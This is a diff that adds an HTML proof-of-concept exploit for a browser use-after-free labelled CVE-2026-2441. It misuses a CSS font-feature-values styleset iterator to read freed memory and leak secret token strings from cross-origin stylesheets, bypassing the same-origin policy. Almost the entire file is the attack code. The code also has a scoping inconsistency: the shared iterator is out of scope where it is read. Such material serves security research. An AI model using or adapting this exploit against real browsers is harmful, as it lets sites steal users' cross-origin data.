@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>x5</title>
+<style>
+@font-feature-values FV { @styleset { a: 1; b: 2; c: 3; } }
+</style>
+</head><body>
+<img style="display:none" src="https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret.css">
+<img style="display:none" src="https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret2.css">
+<div id="bnr" style="font:700 26px monospace;background:#000;color:#fff;padding:8px;white-space:pre-wrap;min-height:60px">X5-START</div>
+<pre id="log" style="font:12px monospace;white-space:pre-wrap"></pre>
+<script>
+// CVE-2026-2441 CORS-bypass demo v5
+// phase A: dangling iterator (aliases HashMap realloc frees old bucket) - synchronous
+// phase B: FIRST parse of 4 fresh cross-origin sheets (105-char styleset names ->
+//          StringImpls in the freed 128B bucket). JS cannot read their rules
+//          (cssRules = SecurityError cross-origin).
+// phase C: stale iterator reads the reclaimed buffer - sk* names = leak
+var URLS = ["https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret%d.css".replace("%d", 3),
+            "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret4.css",
+            "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret5.css",
+            "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret6.css"];
+var out = { entries: [], leak: [], cssReadable: "unknown", errors: [], reads: 0 };
+function banner(t) { document.getElementById("bnr").textContent = t; }
+function publish() {
+  out.leaked = out.leak.length;
+  document.getElementById("log").textContent = JSON.stringify(out, null, 1).slice(0, 2000);
+  banner("X5 CORSBYPASS=" + (out.leak.length > 0) + " TOKENS=" + out.leak.length + " FIRST=" + String(out.leak[0] || "none").slice(0, 40));
+  window.__LAB_RESULT = out;
+}
+function rec(it) { const { value, done } = it.next(); if (done) return null; return [String(value[0]), String(value[1])]; }
+function phaseC(tag) {
+  out.reads++;
+  for (let i = 0; i < 16; i++) {
+    let e;
+    try { e = rec(it); } catch (err) { out.errors.push(tag + ":" + String(err).slice(0, 40)); break; }
+    if (!e) break;
+    out.entries.push(e[0].slice(0, 30));
+    if (/^sk[a-z0-9]{20,}/.test(e[0])) out.leak.push(e[0]);
+  }
+  if (!window.__LAB_RESULT) publish();
+  else publish(); // update with latest state
+}
+// ---- phase A: synchronous at parse ----
+var rule = null;
+for (const s of document.styleSheets) {
+  let rs; try { rs = s.cssRules; } catch (_) { continue;
+  }
+  for (const r of rs) if (r.constructor && r.constructor.name === "CSSFontFeatureValuesRule") { rule = r; break; }
+}
+if (!rule) { banner("X5-NO-RULE"); }
+else {
+  const map = rule.styleset;
+  const it = map.entries();
+  const e1 = rec(it);
+  if (e1) map.delete(e1[0]);
+  for (let i = 0; i < 120; i++) map.set("z" + i.toString(36), i); // realloc: old bucket freed
+  banner("X5-FREED-B" + it.next().done);
+  // ---- phase B: first-ever parse of the cross-origin sheets ----
+  var done = 0;
+  for (const u of URLS) {
+    var l = document.createElement("link");
+    l.rel = "stylesheet"; l.href = u;
+    l.onload = function () { phaseC("L"); };
+    l.onerror = function () { out.errors.push("loaderr"); };
+    document.head.appendChild(l);
+    done++;
+  }
+  // cssReadable proof: JS cannot read the cross-origin sheet rules
+  setTimeout(function () {
+    try {
+      var ls = document.styleSheets[document.styleSheets.length - 1];
+      var n = ls.cssRules.length;
+      out.cssReadable = "yes:" + n;
+    } catch (e) { out.cssReadable = "BLOCKED:" + e.name; }
+    phaseC("T");
+  }, 600);
+}
+</script></body></html>
